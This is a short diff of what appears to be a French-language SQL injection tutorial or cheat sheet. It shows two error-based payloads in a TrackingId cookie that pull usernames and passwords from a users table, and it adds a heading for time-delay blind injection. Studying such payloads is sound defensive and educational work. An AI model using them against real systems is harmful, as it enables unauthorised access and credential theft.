@@ -224,6 +224,8 @@ TrackingId=' AND 1=CAST((SELECT username FROM users LIMIT 1) AS int)--
 TrackingId=' AND 1=CAST((SELECT password FROM users LIMIT 1) AS int)--
 ```
 
+## SQL Injection aveugles par déclenchement de délais
+
 
 
 
